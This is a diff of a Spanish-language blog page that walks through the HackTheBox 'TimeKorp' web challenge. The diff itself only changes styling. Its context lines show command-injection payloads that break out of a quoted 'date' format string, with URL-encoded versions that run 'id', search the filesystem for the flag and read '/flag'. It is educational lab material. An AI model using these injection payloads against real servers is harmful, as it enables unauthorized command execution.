@@ -66,7 +66,7 @@
   
   
     
-    <link rel="stylesheet" href="/scss/custom.min.b542c2069173a6437c963df33773ba9d7c9ad7e72d8efb53c86d0b8b4e219b56.css" integrity="sha256-tULCBpFzpkN8lj3zN3O6nXya1&#43;ctjvtTyG0Li04hm1Y=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/scss/custom.min.610ec726cc2e9adabeec9b8f7367bd9f73d81ad586b027174f1e71af6c3a5322.css" integrity="sha256-YQ7HJswumtq&#43;7JuPc2e9n3PYGtWGsCcXTx5xr2w6UyI=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -221,10 +221,10 @@
 </h1>
 <p>Empezamos el desafío con la IP que nos proporciona <code>HackTheBox</code>, la cual es <code>154.57.164.83:32209</code>.</p>
 <p>Al entrar a la IP nos encontramos con la siguiente página web</p>
-<img alt="Captura de TimeKorp Web Challenge: Solución" width="1724" height="792" decoding="async" src="/images/Pasted image 20260402142319.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de TimeKorp Web Challenge: Solución" width="1724" height="792" decoding="async" src="/images/Pasted image 20260402142319.png">
 <p>Al entrar lo primero que llama la atención son los parámetros de la URL <code>/?format=%H:%M:%S</code></p>
 <p>Probamos insertar texto en la URL para ver el resultado, y vemos que se refleja lo que escribimos</p>
-<img alt="Captura de TimeKorp Web Challenge: Solución" width="1004" height="614" loading="lazy" decoding="async" src="/images/Pasted image 20260402142449.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de TimeKorp Web Challenge: Solución" width="1004" height="614" loading="lazy" decoding="async" src="/images/Pasted image 20260402142449.png">
 <h2 id="command-injection">
   Command Injection
   <a class="heading-link" href="#command-injection">
@@ -235,26 +235,26 @@
 <p>Viendo como responde la web, probablemente el servidor esté ejecutando el siguiente comando</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>date <span style="color:#a5d6ff">&#39;+ Its %H:%M:%S&#39;</span>
 </span></span></code></pre></div><p>Dando como resultado lo que vemos en la web, como se aprecia en el siguiente ejemplo</p>
-<img alt="Captura de TimeKorp Web Challenge: Command Injection" width="249" height="82" loading="lazy" decoding="async" src="/images/Pasted image 20260402143109.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de TimeKorp Web Challenge: Command Injection" width="249" height="82" loading="lazy" decoding="async" src="/images/Pasted image 20260402143109.png">
 <p>Ahora si borramos todos los parámetros tendríamos lo siguiente</p>
-<img alt="Captura de TimeKorp Web Challenge: Command Injection" width="1056" height="570" loading="lazy" decoding="async" src="/images/Pasted image 20260402143240.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de TimeKorp Web Challenge: Command Injection" width="1056" height="570" loading="lazy" decoding="async" src="/images/Pasted image 20260402143240.png">
 <p>Por tanto sabemos que nuestro input se encuentra acá</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>date <span style="color:#a5d6ff">&#39;+ Its {input}&#39;</span>
 </span></span></code></pre></div><p>Para poder inyectar comandos debemos cerrar la comilla, y luego podemos comentar todo con un <code>#</code> para evitar errores.</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>date <span style="color:#a5d6ff">&#39;+ Its &#39;</span>;id <span style="color:#8b949e;font-style:italic">#&#39;</span>
 </span></span></code></pre></div><p>Quedando de la siguiente manera</p>
-<img alt="Captura de TimeKorp Web Challenge: Command Injection" width="323" height="76" loading="lazy" decoding="async" src="/images/Pasted image 20260402143439.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de TimeKorp Web Challenge: Command Injection" width="323" height="76" loading="lazy" decoding="async" src="/images/Pasted image 20260402143439.png">
 <p>Por  lo tanto el parámetro de URL que mandaremos será el siguiente</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>/?format<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#f85149">&#39;</span>;id <span style="color:#8b949e;font-style:italic">#</span>
 </span></span></code></pre></div><p>Al mandarlo vemos que no nos muestra nada</p>
-<img alt="Captura de TimeKorp Web Challenge: Command Injection" width="888" height="596" loading="lazy" decoding="async" src="/images/Pasted image 20260402143536.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de TimeKorp Web Challenge: Command Injection" width="888" height="596" loading="lazy" decoding="async" src="/images/Pasted image 20260402143536.png">
 <p>Esto se debe a que no hemos realizado un <code>URL-Encode</code></p>
 <p>Por tanto realizamos la transformación con el <code>Decoder</code> de <code>Burpsuite</code></p>
-<img alt="Captura de TimeKorp Web Challenge: Command Injection" width="261" height="230" loading="lazy" decoding="async" src="/images/Pasted image 20260402143650.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de TimeKorp Web Challenge: Command Injection" width="261" height="230" loading="lazy" decoding="async" src="/images/Pasted image 20260402143650.png">
 <p>Quedando finalmente nuestro parámetro de URL así</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>/?format<span style="color:#ff7b72;font-weight:bold">=</span>%27%3b%69%64%20%23
 </span></span></code></pre></div><p>Vemos que ahora la web si interpreta nuestro comando <code>id</code></p>
-<img alt="Captura de TimeKorp Web Challenge: Command Injection" width="1164" height="639" loading="lazy" decoding="async" src="/images/Pasted image 20260402143746.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de TimeKorp Web Challenge: Command Injection" width="1164" height="639" loading="lazy" decoding="async" src="/images/Pasted image 20260402143746.png">
 <p><strong>NOTA:</strong> Otros payloads que también funcionarían serían los siguientes, con su respectivo <code>URL-Encoded</code></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#a5d6ff">&#39; | id #
 </span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">&#39;</span>;ls<span style="color:#f85149">&#39;</span>
@@ -270,13 +270,13 @@
 </span></span></code></pre></div><p>Integrado a nuestro payload y <code>URL-Encoded</code> quedarías así</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>%27%3b%66%69%6e%64%20%2f%20%2d%6e%61%6d%65%20%2a%66%6c%61%67%2a%20%32%3e%2f%64%65%76%2f%6e%75%6c%6c%20%23
 </span></span></code></pre></div><p>Encontrando la ruta <code>/flag</code></p>
-<img alt="Captura de TimeKorp Web Challenge: Obteniendo la flag" width="1036" height="611" loading="lazy" decoding="async" src="/images/Pasted image 20260402144110.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de TimeKorp Web Challenge: Obteniendo la flag" width="1036" height="611" loading="lazy" decoding="async" src="/images/Pasted image 20260402144110.png">
 <p>Ahora solo necesitaríamos leer con <code>cat</code>, de la siguiente forma</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /flag
 </span></span></code></pre></div><p>Integrado a nuestro payload y <code>URL-Encoded</code> quedarías así</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>%27%3b%63%61%74%20%2f%66%6c%61%67%20%23
 </span></span></code></pre></div><p>Así encontramos la <code>flag</code> y terminamos el <code>challenge</code></p>
-<img alt="Captura de TimeKorp Web Challenge: Obteniendo la flag" width="1210" height="639" loading="lazy" decoding="async" src="/images/Pasted image 20260402144222.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de TimeKorp Web Challenge: Obteniendo la flag" width="1210" height="639" loading="lazy" decoding="async" src="/images/Pasted image 20260402144222.png">
 
       </div>
 
